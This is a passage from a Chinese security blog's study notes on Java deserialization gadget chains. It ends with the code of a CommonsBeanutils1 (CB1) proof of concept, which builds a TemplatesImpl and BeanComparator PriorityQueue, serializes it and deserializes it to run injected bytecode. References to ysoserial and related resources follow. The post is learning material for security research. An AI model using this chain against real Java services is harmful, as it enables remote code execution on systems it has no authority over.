clazz.getClassLoader().getResourceAsStream(resource);<br>             ByteArrayOutputStream out = new ByteArrayOutputStream()) &#123;<br>            if (in == null) &#123;<br>                throw new IllegalStateException(&quot;找不到类文件: &quot; + resource);<br>            &#125;<br>            byte[] buf = new byte[4096];<br>            int n;<br>            while ((n = in.read(buf)) != -1) &#123;<br>                out.write(buf, 0, n);<br>            &#125;<br>            return out.toByteArray();<br>        &#125; catch (IOException e) &#123;<br>            throw new RuntimeException(e);<br>        &#125;<br><br>    &#125;<br><br>    public static void main(String[] args) throws Exception &#123;<br><br>        TemplatesImpl obj = new TemplatesImpl();<br>        setFieldValue(obj, &quot;_bytecodes&quot;, new byte[][]&#123;gen_bytescode()&#125;);<br>        setFieldValue(obj, &quot;_name&quot;, &quot;HelloTemplatesImpl&quot;);<br>        setFieldValue(obj, &quot;_tfactory&quot;, new TransformerFactoryImpl());<br><br>        BeanComparator comparator =new BeanComparator();<br>        PriorityQueue queue =new PriorityQueue(2,comparator);<br><br>        queue.add(1);<br>        queue.add(1);<br>        setFieldValue(comparator, &quot;property&quot;, &quot;outputProperties&quot;);<br>        setFieldValue(queue, &quot;queue&quot;, new Object[]&#123;obj, obj&#125;);<br><br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(queue);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br><br>&#125;<br></code></pre></td></tr></table></figure>
+
+
+
+
+
+<h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p>《java安全漫谈》</p>
+<p><a target="_blank" rel="noopener" href="https://github.com/Y4tacker/JavaSec/blob/main/2.%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E4%B8%93%E5%8C%BA/">https://github.com/Y4tacker/JavaSec/blob/main/2.%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E4%B8%93%E5%8C%BA/</a></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/frohoff/ysoserial/blob/master/src/main/java/ysoserial/payloads/">https://github.com/frohoff/ysoserial/blob/master/src/main/java/ysoserial/payloads/</a></p>
+
+  </div>
+</article>
+
+
+
+      </div>
+      
+       <div id="footer-post-container">
+  <div id="footer-post">
+
+    <div id="nav-footer" style="display: none">
+      <ul>
+         
+          <li><a href="/home/">Home</a></li>
+         
+          <li><a href="/about/">About</a></li>
+         
+          <li><a href="/tags">Tags</a></li>
+         
+          <li><a href="/archives/">Writing</a></li>
+         
+          <li><a target="_blank" rel="noopener" href="http://github.com/tzvetkov75">Projects</a></li>
+        
+      </ul>
+    </div>
+
+    <div id="toc-footer" style="display: none">
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%BA%8F"><span class="toc-number">1.</span> <span class="toc-text">序</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%85%B3%E4%BA%8E%E6%BC%8F%E6%B4%9E"><span class="toc-number">2.</span> <span class="toc-text">关于漏洞</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%85%B3%E4%BA%8E%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E9%93%BE"><span class="toc-number">3.</span> <span class="toc-text">关于反序列化链</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#URLDNS"><span class="toc-number">3.1.</span> <span class="toc-text">URLDNS</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC1"><span class="toc-number">3.2.</span> <span class="toc-text">CC1</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC6"><span class="toc-number">3.3.</span> <span class="toc-text">CC6</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC3"><span class="toc-number">3.4.</span> <span class="toc-text">CC3</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC2"><span class="toc-number">3.5.</span> <span class="toc-text">CC2</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC4"><span class="toc-number">3.6.</span> <span class="toc-text">CC4</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC5"><span class="toc-number">3.7.</span> <span class="toc-text">CC5</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CC7"><span class="toc-number">3.8.</span> <span class="toc-text">CC7</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CB1"><span class="toc-number">3.9.</span> <span class="toc-text">CB1</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">4.</span> <span class="toc-text">参考</span></a></li></ol>
+    </div>
+
+    <div id="share-footer" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/10/15/blog54/"><i class="fa fa-facebook fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/15/blog54/&text=反序列化专区（一）"><i class="fa fa-twitter fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-linkedin fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/10/15/blog54/&is_video=false&description=反序列化专区（一）"><i class="fa fa-pinterest fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=反序列化专区（一）&body=Check out this article: https://q1ng-li.github.io/2026/10/15/blog54/"><i class="fa fa-envelope fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-get-pocket fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-reddit fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-stumbleupon fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/10/15/blog54/&title=反序列化专区（一）"><i class="fa fa-digg fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/10/15/blog54/&name=反序列化专区（一）&description="><i class="fa fa-tumblr fa-lg" aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+
+    <div id="actions-footer">
+      <ul>
+        <li id="toc"><a class="icon" href="#" onclick='$("#toc-footer").toggle();return false;'><i class="fa fa-list fa-lg" aria-hidden="true"></i> TOC</a></li>
+        <li id="share"><a class="icon" href="#" onclick='$("#share-footer").toggle();return false;'><i class="fa fa-share-alt fa-lg" aria-hidden="true"></i> Share</a></li>
+        <li id="top" style="display:none"><a class="icon" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa fa-chevron-up fa-lg" aria-hidden="true"></i> Top</a></li>
+        <li id="menu"><a class="icon" href="#" onclick='$("#nav-footer").toggle();return false;'><i class="fa fa-bars fa-lg" aria-hidden="true"></i> Menu</a></li>
+      </ul>
+    </div>
+
+  </div>
+</div>
+
+      
+      <footer id="footer">
+  <div class="footer-left">
+    Copyright &copy; 2026 q1ng
+  </div>
+  <div class="footer-right">
+    <nav>
+      <ul>
+         
+          <li><a href="/home/">Home</a></li>
+         
+          <li><a href="/about/">About</a></li>
+         
+          <li><a href="/tags">Tags</a></li>
+         
+          <li><a href="/archives/">Writing</a></li>
+         
+          <li><a target="_blank" rel="noopener" href="http://github.com/tzvetkov75">Projects</a></li>
+        
+      </ul>
+    </nav>
+  </div>
+</footer>
+
+      
+<script src="/lib/justified-gallery/jquery.justifiedGallery.min.js"></script>
+
+
+<script src="/js/main.js"></script>
+
+<!-- Google Analytics -->
+
+<!-- Disqus Comments -->
+
+
+    </div>
+</body>
+</html>
